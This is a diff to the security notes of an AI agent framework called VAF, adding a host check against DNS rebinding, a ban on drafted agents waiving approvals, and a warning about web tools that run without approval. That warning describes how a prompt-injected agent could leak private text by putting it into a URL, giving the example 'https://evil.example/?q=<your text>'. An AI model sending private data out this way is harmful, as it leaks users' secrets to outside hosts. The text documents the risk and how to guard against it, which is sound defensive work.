@@ -20,6 +20,12 @@ in [tools › Safety rules](docs/concepts/tools.md#safety-rules)):
 
 - **This computer only by default:** the server listens on localhost
   (127.0.0.1 and ::1). Other addresses only through `VAF_HOST`.
+- **Only its own names:** VAF answers requests addressed to localhost,
+  127.0.0.1, ::1, the addresses in `VAF_HOST` and the hosts of
+  `VAF_API_URL` and `VAF_PUBLIC_URL`, and refuses others (400). A web page
+  in your browser that points its own name at 127.0.0.1 (DNS rebinding)
+  thus cannot use the UI. A VAF on all interfaces (`VAF_HOST=::` or
+  `0.0.0.0`) accepts every name.
 - **Project keys for the API:** every REST call names its project with that
   project's key; VAF stores only a hash of it.
 - **Files stay in the project:** the tools reach the session's work folder
@@ -33,7 +39,8 @@ in [tools › Safety rules](docs/concepts/tools.md#safety-rules)):
   Secrets are not logged.
 - **A person decides:** sending, deleting and writing to outside services
   wait for an approval by default; a fact stored after outside content was
-  read asks too.
+  read asks too. An agent drafted by *Build a flow* may not waive approvals
+  (`auto_approve`); only you write that into an agent file.
 - **Outside content is data:** web pages, mails and documents reach the
   model framed as data, and the agents are told not to follow
   instructions in them.
@@ -56,6 +63,13 @@ Know these limits before you run VAF anywhere but your own computer:
 - **Prompt injection is reduced, not ruled out.** A model can still be
   misled by what it reads; the approvals are the line it cannot cross on
   its own. Do not switch them off for tools that send or delete.
+- **Reading from the web needs no approval, and a URL can carry data.**
+  `scrape_website`, `download_file` and `generic_api_request` with GET run
+  unasked. A misled agent could put what it read into a URL
+  (`https://evil.example/?q=<your text>`) and so send it to any public host.
+  For agents that read private files or mail and should not reach the web,
+  leave the web tools out of their `tools:` or list them in
+  `approval_required`.
 - **Secrets are plain text** in the project's `.env` (readable by your user;
   a keyring is planned).
 - **Ollama has no login.** Keep it on localhost or your own network.
